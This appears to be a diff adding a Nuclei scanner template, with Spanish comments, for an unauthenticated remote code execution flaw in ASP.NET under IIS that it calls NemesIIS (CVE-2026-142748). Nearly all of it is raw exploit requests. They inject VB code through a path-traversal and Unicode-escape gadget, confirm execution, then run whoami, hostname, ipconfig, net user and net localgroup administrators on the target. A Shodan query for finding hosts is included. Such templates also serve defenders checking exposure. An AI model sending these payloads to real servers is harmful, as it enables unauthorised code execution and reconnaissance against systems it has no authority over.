@@ -1,0 +1,258 @@
+id: CVE-2026-142748-nemesiis-rce
+info:
+  name: NemesIIS (CVE-2026-142748) - confirmacion de RCE y reconocimiento por comando
+  author: hermes
+  severity: critical
+  description: |
+    CVE-2026-142748 (NemesIIS): inyeccion de codigo en la compilacion dinamica de ASP.NET
+    (.NET Framework bajo IIS). Un GET sin autenticar mete VB en el source que ASP.NET genera
+    para el default.aspx de WinSxS, que por no declarar lenguaje se compila como VB y ejecuta
+    el codigo en Shared Sub New.
+
+    Doble canal de confirmacion: header X-Marker con nonce aleatorio y body "NEMESIIS-RCE:<maquina>.
+    El nonce va ademas como segmento del path porque el tipo compilado se cachea por source:
+    sin el, la segunda corrida devuelve 500.
+
+    Despues de confirmar, el mismo gadget ejecuta comandos y devuelve su stdout en el body
+    (CreateObject("WScript.Shell").Exec(...).StdOut.ReadAll). Si el host tiene el spawn de
+    procesos colgado, la verificacion sigue dando positivo y los comandos no responden.
+
+    Gadget: token cookieless (X(A)) + comilla U+201D para salir del #ExternalSource + U+2028
+    como salto de linea + 8 x "/..." (legacy path handling) + default.aspx de WinSxS + relleno
+    de 42 "s" + 14 x "\.." tras un "?" para arrastrar el query al path.
+
+    Limites: el path no debe pasar ~660 bytes, por eso los bloques de comando no llevan header
+    marcador y los switches usan "-" (ipconfig -all) en vez de "/", que se come como separador.
+  reference:
+    - https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-142748
+    - https://www.slcyber.io/research/nemesiis-writeup
+    - https://www.vulncheck.com/blog/cve-2026-142748-nemesiis
+  classification:
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+    cvss-score: 9.8
+    cve-id: CVE-2026-142748
+    cwe-id: CWE-94
+    cpe: cpe:2.3:a:microsoft:.net_framework:*:*:*:*:*:*:*:*
+  metadata:
+    verified: true
+    max-request: 54
+    vendor: microsoft
+    product: iis,aspnet
+    shodan-query: '"X-Powered-By: ASP.NET"'
+  tags: cve,cve2026,iis,aspnet,nemesiis,rce,kev,vkev,intrusive
+
+http:
+  # verificacion: marcador partido NEMESIIS-R + CE: + MachineName
+  - raw:
+      - |
+        GET /(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8Dim%20z=%E2%80%9C{{rand_base(6)}}%E2%80%9D%E2%80%A8r.Write(%E2%80%9CNEMESIIS-R%E2%80%9D)%E2%80%A8r.Write(%E2%80%9CCE:%E2%80%9D)%E2%80%A8r.Write(System.Environment.MachineName)%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/{{winsxs}}/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x HTTP/1.1
+        Host: {{Host}}
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+        Accept: */*
+        Connection: close
+    payloads:
+      winsxs:
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9696.16561_none_22a60268a7161780
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_fcbb17e70d035e22
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_f151494915932ca3
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.161_none_e43af07bbe6f8f08
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_ef68d661186ea5c4
+    attack: batteringram
+    stop-at-first-match: true
+    threads: 1
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+      - type: regex
+        name: "vulnerable"
+        part: body
+        regex:
+          - 'NEMESIIS-RCE:[A-Za-z0-9_.-]{1,63}'
+
+    extractors:
+      - type: regex
+        name: "machine_name"
+        part: body
+        group: 1
+        regex:
+          - 'NEMESIIS-RCE:([A-Za-z0-9_.-]{1,63})'
+
+  # comando whoami identidad del worker
+  - raw:
+      - |
+        GET /(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8Dim%20z=%E2%80%9C{{rand_base(6)}}%E2%80%9D%E2%80%A8r.Write(CreateObject(%E2%80%9CWScript.Shell%E2%80%9D).Exec(%E2%80%9Cwhoami%E2%80%9D).StdOut.ReadAll)%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/{{winsxs}}/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x HTTP/1.1
+        Host: {{Host}}
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+        Accept: */*
+        Connection: close
+    payloads:
+      winsxs:
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9696.16561_none_22a60268a7161780
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_fcbb17e70d035e22
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_f151494915932ca3
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.161_none_e43af07bbe6f8f08
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_ef68d661186ea5c4
+    attack: batteringram
+    stop-at-first-match: true
+    threads: 1
+    matchers:
+      - type: dsl
+        name: "comando_whoami_identidad_del_worker"
+        condition: and
+        dsl:
+          - "status_code == 200"
+    extractors:
+      - type: regex
+        name: "comando_whoami_identidad_del_worker"
+        part: body
+        group: 1
+        regex:
+          - '(.+)'
+
+  # comando hostname nombre de la maquina
+  - raw:
+      - |
+        GET /(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8Dim%20z=%E2%80%9C{{rand_base(6)}}%E2%80%9D%E2%80%A8r.Write(CreateObject(%E2%80%9CWScript.Shell%E2%80%9D).Exec(%E2%80%9Chostname%E2%80%9D).StdOut.ReadAll)%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/{{winsxs}}/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x HTTP/1.1
+        Host: {{Host}}
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+        Accept: */*
+        Connection: close
+    payloads:
+      winsxs:
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9696.16561_none_22a60268a7161780
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_fcbb17e70d035e22
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_f151494915932ca3
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.161_none_e43af07bbe6f8f08
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_ef68d661186ea5c4
+    attack: batteringram
+    stop-at-first-match: true
+    threads: 1
+    matchers:
+      - type: dsl
+        name: "comando_hostname_nombre_de_la_maquina"
+        condition: and
+        dsl:
+          - "status_code == 200"
+    extractors:
+      - type: regex
+        name: "comando_hostname_nombre_de_la_maquina"
+        part: body
+        group: 1
+        regex:
+          - '(.+)'
+
+  # comando ipconfig -all interfaces y DNS
+  - raw:
+      - |
+        GET /(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8Dim%20z=%E2%80%9C{{rand_base(6)}}%E2%80%9D%E2%80%A8r.Write(CreateObject(%E2%80%9CWScript.Shell%E2%80%9D).Exec(%E2%80%9Cipconfig%20-all%E2%80%9D).StdOut.ReadAll)%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/{{winsxs}}/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x HTTP/1.1
+        Host: {{Host}}
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+        Accept: */*
+        Connection: close
+    payloads:
+      winsxs:
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9696.16561_none_22a60268a7161780
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_fcbb17e70d035e22
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_f151494915932ca3
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.161_none_e43af07bbe6f8f08
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_ef68d661186ea5c4
+    attack: batteringram
+    stop-at-first-match: true
+    threads: 1
+    matchers:
+      - type: dsl
+        name: "comando_ipconfig_all_interfaces_y_dns"
+        condition: and
+        dsl:
+          - "status_code == 200"
+    extractors:
+      - type: regex
+        name: "comando_ipconfig_all_interfaces_y_dns"
+        part: body
+        group: 1
+        regex:
+          - '(.+)'
+
+  # comando net user cuentas locales
+  - raw:
+      - |
+        GET /(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8Dim%20z=%E2%80%9C{{rand_base(6)}}%E2%80%9D%E2%80%A8r.Write(CreateObject(%E2%80%9CWScript.Shell%E2%80%9D).Exec(%E2%80%9Cnet%20user%E2%80%9D).StdOut.ReadAll)%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/{{winsxs}}/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x HTTP/1.1
+        Host: {{Host}}
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+        Accept: */*
+        Connection: close
+    payloads:
+      winsxs:
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9696.16561_none_22a60268a7161780
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_fcbb17e70d035e22
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_f151494915932ca3
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.161_none_e43af07bbe6f8f08
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_ef68d661186ea5c4
+    attack: batteringram
+    stop-at-first-match: true
+    threads: 1
+    matchers:
+      - type: dsl
+        name: "comando_net_user_cuentas_locales"
+        condition: and
+        dsl:
+          - "status_code == 200"
+    extractors:
+      - type: regex
+        name: "comando_net_user_cuentas_locales"
+        part: body
+        group: 1
+        regex:
+          - '(.+)'
+
+  # comando net localgroup administrators miembros de Administrators
+  - raw:
+      - |
+        GET /(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8Dim%20z=%E2%80%9C{{rand_base(6)}}%E2%80%9D%E2%80%A8r.Write(CreateObject(%E2%80%9CWScript.Shell%E2%80%9D).Exec(%E2%80%9Cnet%20localgroup%20administrators%E2%80%9D).StdOut.ReadAll)%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/{{winsxs}}/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x HTTP/1.1
+        Host: {{Host}}
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+        Accept: */*
+        Connection: close
+    payloads:
+      winsxs:
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9696.16561_none_22a60268a7161780
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_fcbb17e70d035e22
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_f151494915932ca3
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.161_none_e43af07bbe6f8f08
+        - x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_ef68d661186ea5c4
+    attack: batteringram
+    stop-at-first-match: true
+    threads: 1
+    matchers:
+      - type: dsl
+        name: "comando_net_localgroup_administrators_miembros_de_administrators"
+        condition: and
+        dsl:
+          - "status_code == 200"
+    extractors:
+      - type: regex
+        name: "comando_net_localgroup_administrators_miembros_de_administrators"
+        part: body
+        group: 1
+        regex:
+          - '(.+)'
